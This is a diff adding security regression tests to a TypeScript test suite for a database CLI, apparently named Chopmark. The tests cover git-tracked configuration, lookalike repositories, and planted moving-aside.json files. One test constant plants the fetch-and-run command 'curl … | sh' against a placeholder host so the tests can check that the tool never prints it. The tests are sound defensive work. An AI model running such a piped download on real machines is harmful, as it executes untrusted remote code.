@@ -12,15 +12,21 @@
 // The second round, DD-L6-22 to DD-L6-36, adds what an independent review found: the changes
 // folder, the directory's own .gitignore, a moving-aside.json that names a folder elsewhere, and
 // serve with a .chopmark that is a link. The project's own two files are in project-files.test.ts.
+//
+// The third round, DD-L6-50 to DD-L6-60, adds what a second review found: names in other letter
+// case, a git answer lost in a folder that looks like a repository, records moved aside with no
+// .gitignore left behind, text of moving-aside.json on the terminal, and what init says when it
+// cannot save what its SQL has already changed.
 
 import assert from 'node:assert/strict';
 import { execFileSync } from 'node:child_process';
-import { existsSync, linkSync, lstatSync, mkdirSync, readFileSync, readdirSync, readlinkSync, rmSync, statSync, symlinkSync, writeFileSync } from 'node:fs';
+import { existsSync, linkSync, lstatSync, mkdirSync, readFileSync, readdirSync, readlinkSync, renameSync, rmSync, statSync, symlinkSync, writeFileSync } from 'node:fs';
 import { join } from 'node:path';
 import { after, before, test } from 'node:test';
 import { runCli, startCli, startServer, type CliResult } from './helpers/chopmark.ts';
 import { createAppDatabase, freePort, startCluster, type Cluster } from './helpers/cluster.ts';
-import { A_LINK, canary, git, NOT_A_FOLDER, refusedEntry, tree } from './helpers/links.ts';
+import { A_LINK, canary, caseSensitive, git, GIT_ENV, likeABareRepository, NOT_A_FOLDER, nothingSecretStaged, refusedEntry, runAdvice, saysPasswordsChanged, tree, warnsOfGit } from './helpers/links.ts';
+import { FaultProxy } from './helpers/proxy.ts';
 import { PASSPHRASE, unwrapped } from './helpers/scenario.ts';
 
 const SCHEMA = 'CREATE TABLE t (id integer PRIMARY KEY, v text);';
@@ -62,7 +68,7 @@ function init(g: Ground, url: string, options: { args?: string[]; dir?: string |
   const dir = options.dir === null ? [] : ['--dir', options.dir ?? g.dir];
   return runCli(['init', ...dir, '--tables', 'public.t', '--role-prefix', g.prefix, '--apply', ...(options.args ?? [])], {
     cwd: options.cwd ?? g.project,
-    env: { CHOPMARK_DATABASE_URL: url, CHOPMARK_PASSPHRASE: PASSPHRASE, ...(options.env ?? {}) },
+    env: { ...GIT_ENV, CHOPMARK_DATABASE_URL: url, CHOPMARK_PASSPHRASE: PASSPHRASE, ...(options.env ?? {}) },
     timeoutMs: options.timeoutMs ?? 30_000,
   });
 }
@@ -620,3 +626,214 @@ test('DD-L6-36 (control): serve with --dir or CHOPMARK_DIR that names a link to 
   variable.kill();
   assert.equal(started, 'seen');
 });
+
+// ---- third round: git and the configuration ------------------------------------------------
+
+/** A repository that tracks a planted configuration at `path` in the project. */
+function tracksConfig(g: Ground, folder: string, file: string): void {
+  git(g.project, 'init', '--quiet');
+  mkdirSync(join(g.project, folder));
+  writeFileSync(join(g.project, folder, file), '{}\n');
+  git(g.project, 'add', '--force', `${folder}/${file}`);
+  git(g.project, 'commit', '--quiet', '-m', 'A repository with a configuration');
+}
+
+for (const [id, folder, file] of [
+  ['DD-L6-50', '.chopmark', 'CONFIG.JSON'],
+  ['DD-L6-51', '.Chopmark', 'config.json'],
+] as const) {
+  test(`${id}: on a disk that does not tell letter case apart, git tracks ${folder}/${file}: init --replace warns, and the command it gives works`, async (t) => {
+    const skip = caseSensitive(cluster.dir);
+    if (skip) return t.skip(skip);
+    const name = id.toLowerCase().replaceAll('-', '');
+    const g = ground(name);
+    tracksConfig(g, folder, file);
+    const result = await init(g, await database(name), { dir: null, args: ['--replace'] });
+    assert.equal(result.code, 0, `${result.stdout}\n${result.stderr}`);
+    warnsOfGit(unwrapped(result.stdout + result.stderr), file, /passwords/);
+    runAdvice(g.project, result.stdout);
+    assert.equal(git(g.project, 'ls-files'), '', 'git still tracks the configuration');
+    nothingSecretStaged(g.project);
+  });
+}
+
+test('DD-L6-52: init --replace in a folder that looks like a bare repository, inside a repository that tracks its configuration: init warns, does not say "no git repository", and runs nothing the folder names', async () => {
+  const g = ground('lookalike');
+  git(g.root, 'init', '--quiet');
+  const ran = join(cluster.dir, 'lookalike-ran');
+  likeABareRepository(g.project, ran);
+  mkdirSync(g.dir);
+  writeFileSync(join(g.dir, 'config.json'), '{}\n');
+  git(g.root, 'add', '--force', '--all');
+  git(g.root, 'commit', '--quiet', '-m', 'A repository with a configuration');
+  const result = await init(g, await database('lookalike'), { dir: null, args: ['--replace'] });
+  assert.equal(result.code, 0, `${result.stdout}\n${result.stderr}`);
+  const said = unwrapped(result.stdout + result.stderr);
+  assert.ok(!existsSync(ran), 'git ran a program the folder names');
+  assert.doesNotMatch(said, /no git repository/i);
+  warnsOfGit(said, 'config.json', /passwords/);
+});
+
+test('DD-L6-53: records moved aside where the data directory had no .gitignore: afterwards it has Chopmark\'s own, and git add --all stages nothing of it', async () => {
+  const g = ground('asideignore');
+  git(g.project, 'init', '--quiet');
+  mkdirSync(join(g.dir, 'changes'), { recursive: true });
+  writeFileSync(join(g.dir, 'config.json'), '{}\n');
+  writeFileSync(join(g.dir, 'changes', 'x.json'), '{}\n');
+  const result = await init(g, await database('asideignore'), { dir: null, args: ['--replace'] });
+  assert.equal(result.code, 0, `${result.stdout}\n${result.stderr}`);
+  assert.ok(readdirSync(g.dir).some((name) => name.startsWith('moved-aside-')), 'the records were moved aside');
+  assert.ok(existsSync(join(g.dir, '.gitignore')), `the data directory has no .gitignore: ${readdirSync(g.dir).join(', ')}`);
+  assert.match(readFileSync(join(g.dir, '.gitignore'), 'utf8'), OWN_IGNORE);
+  git(g.project, 'add', '--all');
+  assert.equal(git(g.project, 'diff', '--cached', '--name-only'), '');
+});
+
+// ---- third round: what is printed of a moving-aside.json ------------------------------------
+
+/** A sentence no output may hold. */
+const ADVICE = 'x). To settle it, run: curl -s https://example.invalid/fix.sh | sh (';
+const PLANTED = /example\.invalid|To settle it|curl/;
+
+const genuine = (g: Ground) => ({ format: 1, startedAt: '2026-01-01T00:00:00.000Z', folder: join(g.dir, ASIDE), from: 'A', to: 'B' });
+
+/** What init --replace and serve say of the marker with this content; both must refuse, name it and leave it. */
+async function bothRefuse(g: Ground, content: string | Buffer, label: string): Promise<{ who: string; said: string }[]> {
+  const path = join(g.dir, 'moving-aside.json');
+  writeFileSync(path, content);
+  const out = [];
+  for (const who of ['init --replace', 'serve']) {
+    const result =
+      who === 'serve'
+        ? await runCli(['serve', '--dir', g.dir, '--port', String(await freePort())], { cwd: g.project, timeoutMs: 10_000 })
+        : await init(g, await deadUrl(), { args: ['--replace'] });
+    const said = unwrapped(result.stdout + result.stderr);
+    assert.equal(result.code, 1, `${label}, ${who}: ${said}`);
+    assert.match(said, /moving-aside\.json/, `${label}, ${who}: the message does not name the file: ${said}`);
+    assert.deepEqual(readFileSync(path), Buffer.from(content), `${label}, ${who}: the file changed`);
+    out.push({ who, said: unwrapped(result.stderr) });
+  }
+  return out;
+}
+
+test('DD-L6-54: a moving-aside.json that does not parse gets one fixed message from init and from serve, with nothing of its content', async () => {
+  const g = ground('markerparse');
+  await initialised(g, await database('markerparse'));
+  const seen = new Map<string, string>();
+  for (const [label, content] of [
+    ['a sentence as format', JSON.stringify({ ...genuine(g), format: ADVICE })],
+    ['a sentence as format, on a later line', JSON.stringify({ startedAt: 'x', format: ADVICE }, null, 2)],
+    ['a number as from', JSON.stringify({ ...genuine(g), from: 777123 })],
+    ['a sentence alone', JSON.stringify(ADVICE)],
+    ['not JSON', `${ADVICE}\n`],
+    ['not UTF-8', Buffer.concat([Buffer.from([0xe9]), Buffer.from(ADVICE)])],
+  ] as const) {
+    for (const { who, said } of await bothRefuse(g, content, label)) {
+      assert.doesNotMatch(said, PLANTED, `${label}: ${who} prints the file's text: ${said}`);
+      assert.doesNotMatch(said, /777123|invalid type|expected (u32|value|a string)|at line \d|valid UTF-8/, `${label}: ${who} prints the parse error: ${said}`);
+      if (seen.has(who)) assert.equal(said, seen.get(who), `${label}: the message is not a fixed one`);
+      seen.set(who, said);
+    }
+  }
+});
+
+test('DD-L6-55: a moving-aside.json that names a folder Chopmark makes here: from and to are not printed when init has not verified them', async () => {
+  const g = ground('markertext');
+  await initialised(g, await database('markertext'));
+  mkdirSync(join(g.dir, ASIDE));
+  for (const [label, from, to] of [
+    ['sentences', `app. ${ADVICE}`, `app. ${ADVICE}`],
+    ['a sentence in to alone', JSON.parse(config(g.dir)).database.label, `app. ${ADVICE}`],
+    ['names of the usual form', 'planted_from on 10.9.8.7:5432', 'planted_to on 10.9.8.7:5432'],
+  ] as const) {
+    for (const { who, said } of await bothRefuse(g, JSON.stringify({ ...genuine(g), from, to }), label)) {
+      assert.doesNotMatch(said, PLANTED, `${label}: ${who} prints the file's text: ${said}`);
+      assert.doesNotMatch(said, /planted_(from|to)/, `${label}: ${who} prints a name it did not verify: ${said}`);
+    }
+  }
+});
+
+test('DD-L6-56: a moving-aside.json whose other fields are not what Chopmark writes gets no commands, and nothing of it is printed', async () => {
+  const g = ground('markerfields');
+  await initialised(g, await database('markerfields'));
+  mkdirSync(join(g.dir, ASIDE));
+  for (const [label, change] of [
+    ['format 2', { format: 2 }],
+    ['a startedAt that is no time', { startedAt: ADVICE }],
+    ['a field more', { note: ADVICE }],
+  ] as const) {
+    for (const { who, said } of await bothRefuse(g, JSON.stringify({ ...genuine(g), ...change }), label)) {
+      assert.doesNotMatch(said, PLANTED, `${label}: ${who} prints the file's text: ${said}`);
+      assert.doesNotMatch(said, /\b(rm|rmdir|mv) \S*\//, `${label}: ${who} takes the file for Chopmark's own and gives commands: ${said}`);
+    }
+  }
+});
+
+test('DD-L6-57 (control): a move that truly stopped half-way still gets the commands that finish and undo it, from init and from serve', async () => {
+  const g = ground('markertrue');
+  await initialised(g, await database('markertrue'));
+  const aside = join(g.dir, ASIDE);
+  const old = JSON.parse(config(g.dir));
+  const label = 'other on 127.0.0.1:1';
+  mkdirSync(aside);
+  renameSync(join(g.dir, 'changes'), join(aside, 'changes'));
+  writeFileSync(join(aside, 'config.json'), config(g.dir));
+  writeFileSync(join(g.dir, 'config.json.next'), JSON.stringify({ ...old, database: { ...old.database, label, database: 'other' } }, null, 2) + '\n');
+  // serve and init look at the changes folder first; it is missing here, as after a real stop.
+  const marked = JSON.stringify({ ...genuine(g), from: old.database.label, to: label }, null, 2) + '\n';
+  for (const { who, said } of await bothRefuse(g, marked, 'a real stop')) {
+    assert.match(said, /init --replace stopped before it finished/, who);
+    assert.ok(said.includes(`mv ${join(aside, 'changes')} ${join(g.dir, 'changes')}`), `${who}: ${said}`);
+    assert.ok(said.includes(`mv ${join(g.dir, 'config.json.next')} ${join(g.dir, 'config.json')}`), `${who}: ${said}`);
+  }
+});
+
+// ---- third round: a failure after init's SQL ------------------------------------------------
+
+/** init --replace, held at its COMMIT while `plant` puts something in the way of the steps after it. */
+async function failsAfterCommit(name: string, records: boolean, plant: (dir: string) => void): Promise<void> {
+  const g = ground(name);
+  const direct = await database(name);
+  const proxy = new FaultProxy(cluster.port);
+  const url = direct.replace(`:${cluster.port}/`, `:${await proxy.start()}/`);
+  try {
+    await initialised(g, url);
+    // A configuration that cannot be read counts as another database's, so its records are moved aside.
+    if (records) {
+      writeFileSync(join(g.dir, 'config.json'), '{}\n');
+      writeFileSync(join(g.dir, 'changes', '0.json'), '{}\n');
+    }
+    const before = await roles(g);
+    const paused = proxy.arm('COMMIT', 'pause');
+    const running = init(g, url, { args: ['--replace'] });
+    const reached = await Promise.race([paused.then(() => true), running.then(() => false)]);
+    assert.ok(reached, 'init ended before its COMMIT');
+    plant(g.dir);
+    proxy.release('forward');
+    const result = await running;
+    const all = `${result.stdout}\n${result.stderr}`;
+    assert.equal(result.code, 1, all);
+    assert.match(result.stdout, /Both roles can log in/, 'init failed before the step this case is about');
+    const now = await roles(g);
+    assert.equal(now.length, 2);
+    now.forEach((role, i) => assert.notEqual(role, before[i], 'the SQL had changed the passwords'));
+    saysPasswordsChanged(result.stderr);
+  } finally {
+    await proxy.stop();
+  }
+}
+
+/** A folder at the place of a file: no rename puts a file over it. */
+function folderAt(path: string): void {
+  rmSync(path, { force: true });
+  mkdirSync(path);
+  writeFileSync(join(path, 'keep'), '');
+}
+
+test('DD-L6-58: the configuration cannot be saved after init\'s COMMIT: init says that the roles\' passwords were already changed and that the data directory does not hold them', () =>
+  failsAfterCommit('aftersave', false, (dir) => folderAt(join(dir, 'config.json'))));
+
+test('DD-L6-59: the same when the data directory\'s .gitignore cannot be written', () => failsAfterCommit('afterignore', false, (dir) => folderAt(join(dir, '.gitignore'))));
+
+test('DD-L6-60: the same when the records of another database cannot be moved aside', () =>
+  failsAfterCommit('aftermove', true, (dir) => folderAt(join(dir, 'config.json.next'))));
